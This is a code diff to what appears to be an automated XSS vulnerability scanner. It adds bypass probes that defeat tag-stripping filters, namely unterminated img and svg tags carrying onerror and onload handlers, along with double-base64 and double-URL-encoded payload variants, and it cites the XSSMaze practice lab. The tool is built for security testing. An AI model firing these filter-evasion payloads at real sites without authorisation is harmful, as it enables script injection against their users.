@@ -109,6 +109,15 @@ _ENCODED_REFLECTION_CONTEXTS = frozenset({
     "html_element", "svg_context", "math_context",
 })
 
+# Phase 264: single-pass tag-regex filters (``<[^>]+>``) only strip COMPLETE
+# tags.  An unterminated tag with a trailing space leaves the handler value
+# valid, and the page markup after the reflection point supplies the closing
+# ``>`` (XSSMaze edgefilter-level2).
+_UNTERMINATED_TAG_PAYLOADS = (
+    "<img src=x onerror=alert(1) ",
+    "<svg onload=alert(1) ",
+)
+
 
 def _fullwidth_markup(s: str) -> str:
     """Map ASCII punctuation to fullwidth forms, keeping alphanumerics/``_``.
@@ -822,31 +831,41 @@ class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
                     # "Decode Error" for the plain marker).  Probe with
                     # base64(marker); if the decoded marker reflects, run the
                     # encoded-reflection fallback on the observed context.
+                    # Phase 264: also probe base64(base64(marker)) for
+                    # double-base64 endpoints (XSSMaze decode-level4).
                     _bm = base64.b64encode(
                         marker.encode("utf-8")).decode("ascii")
-                    _bp = self._set_param(params, data, param, _bm, is_body)
-                    _sp, _sd = self._skip_filtered(_bp["params"], _bp["data"])
-                    try:
-                        _bresp = req.request(method, url, params=_sp,
-                                             data=_sd)
-                        self._bump()
-                        self.coverage.record_request(url, method)
-                    except Exception:
-                        _bresp = None
-                    if _bresp is not None and marker in (_bresp.text or ""):
-                        _bsel = ctx.analyze_all(_bresp.text, marker)
-                        _bctx = _bsel["context"]
-                        if _bctx in _ENCODED_REFLECTION_CONTEXTS:
-                            self.coverage.record_param(
-                                url, param, in_body=is_body, method=method,
-                                reflected=True, context=_bctx)
-                            if self._try_encoded_reflection(
-                                    req, url, method, params, data, param,
-                                    is_body, _bctx):
+                    _bm2 = base64.b64encode(
+                        _bm.encode("utf-8")).decode("ascii")
+                    for _candidate in (_bm, _bm2):
+                        _bp = self._set_param(params, data, param, _candidate,
+                                              is_body)
+                        _sp, _sd = self._skip_filtered(_bp["params"],
+                                                       _bp["data"])
+                        try:
+                            _bresp = req.request(method, url, params=_sp,
+                                                 data=_sd)
+                            self._bump()
+                            self.coverage.record_request(url, method)
+                        except Exception:
+                            _bresp = None
+                        if (_bresp is not None
+                                and marker in (_bresp.text or "")):
+                            _bsel = ctx.analyze_all(_bresp.text, marker)
+                            _bctx = _bsel["context"]
+                            if _bctx in _ENCODED_REFLECTION_CONTEXTS:
                                 self.coverage.record_param(
                                     url, param, in_body=is_body,
-                                    method=method, confirmed=True)
-                                self.coverage.record_finding(url, method)
+                                    method=method, reflected=True,
+                                    context=_bctx)
+                                if self._try_encoded_reflection(
+                                        req, url, method, params, data,
+                                        param, is_body, _bctx):
+                                    self.coverage.record_param(
+                                        url, param, in_body=is_body,
+                                        method=method, confirmed=True)
+                                    self.coverage.record_finding(url, method)
+                            break
                 return  # not reflected -> skip
         else:
             reflected_marker = marker
@@ -1044,6 +1063,13 @@ class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
         if (not confirmed and not marker_escaped and not csp_strict
                 and context in _ENCODED_REFLECTION_CONTEXTS):
             confirmed = self._try_encoded_reflection(
+                req, url, method, params, data, param, is_body, context)
+        # Phase 264: single-pass tag-regex filters drop COMPLETE tags only.
+        # Leave the tag unterminated with a trailing space and let the page's
+        # own trailing markup supply the `>` (XSSMaze edgefilter-level2).
+        if (not confirmed and not marker_escaped and not csp_strict
+                and context == "html_element"):
+            confirmed = self._try_unterminated_tag(
                 req, url, method, params, data, param, is_body, context)
         # Phase 33: parameter position shifting (Burp-style).  WAFs often
         # guard only the parameter's ORIGINAL location (query or body).
@@ -1533,7 +1559,8 @@ class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
             detail=f"param='{param}' encoded-reflection fallback")
         for chain_name in ("fullwidth_markup", "triple_url_encode",
                            "html_entity_selective", "b64_url_encode",
-                           "b64_encode"):
+                           "b64_encode", "double_url_encode",
+                           "b64x2_encode"):
             self._check_cancel()
             token = "xssv_" + secrets.token_hex(4)
             marked = verifier.mark("<svg onload=alert(1)>", token)
@@ -1552,6 +1579,12 @@ class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
                            .replace('"', "&quot;").replace("'", "&#39;"))
             elif chain_name == "b64_url_encode":
                 one = urllib.parse.quote(marked, safe="")
+                variant = base64.b64encode(one.encode("utf-8")).decode("ascii")
+            elif chain_name == "double_url_encode":
+                variant = urllib.parse.quote(
+                    urllib.parse.quote(marked, safe=""), safe="")
+            elif chain_name == "b64x2_encode":
+                one = base64.b64encode(marked.encode("utf-8")).decode("ascii")
                 variant = base64.b64encode(one.encode("utf-8")).decode("ascii")
             else:
                 variant = base64.b64encode(
@@ -1589,6 +1622,61 @@ class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
                 continue
             self._record(req, url, method, param, is_body, "reflected",
                          context, variant, [chain_name], v, resp, token)
+            return True
+        return False
+
+    def _try_unterminated_tag(self, req, url, method, params, data, param,
+                              is_body, context):
+        """Phase 264: bounded fallback for single-pass tag-stripping filters.
+
+        A filter like ``re.sub(r"<[^>]+>", "", value)`` only removes complete
+        tags.  An unterminated tag ending in whitespace keeps the event
+        handler's JS valid, and the markup that follows the reflection point
+        supplies the closing ``>``.  Confirmation still goes through the
+        semantic verifier and payload-survival gate, so an endpoint that
+        HTML-escapes the value rejects the probe.
+        """
+        self.coverage.touch_layer(
+            url, "L1_reflected", method,
+            detail=f"param='{param}' unterminated-tag fallback")
+        for template in _UNTERMINATED_TAG_PAYLOADS:
+            self._check_cancel()
+            token = "xssv_" + secrets.token_hex(4)
+            marked = verifier.mark(template, token)
+            if token not in marked:
+                continue
+            variant = marked
+            self.coverage.record_param(url, param, in_body=is_body,
+                                       method=method,
+                                       payload_class=context,
+                                       payloads_sent=1)
+            probe = self._set_param(params, data, param, variant, is_body)
+            try:
+                resp = req.request(method, url, params=probe["params"],
+                                   data=probe["data"])
+                self._bump()
+                self.coverage.record_request(url, method)
+            except Exception:
+                continue
+            w = wafmod.detect(resp)
+            if w["waf"]:
+                with self._lock:
+                    if not self.waf_name:
+                        self.waf_name = w["waf"]
+            if w["blocked"] and w["reason"]:
+                continue
+            resp_text = resp.text or ""
+            if token not in resp_text:
+                continue
+            v = verifier.verify_semantic(
+                resp_text, token, response_headers=dict(resp.headers))
+            if not v["confirmed"]:
+                continue
+            if not verifier.payload_survived(resp_text, variant):
+                continue
+            self._record(req, url, method, param, is_body, "reflected",
+                         context, variant, ["unterminated_tag"], v, resp,
+                         token)
             return True
         return False
 
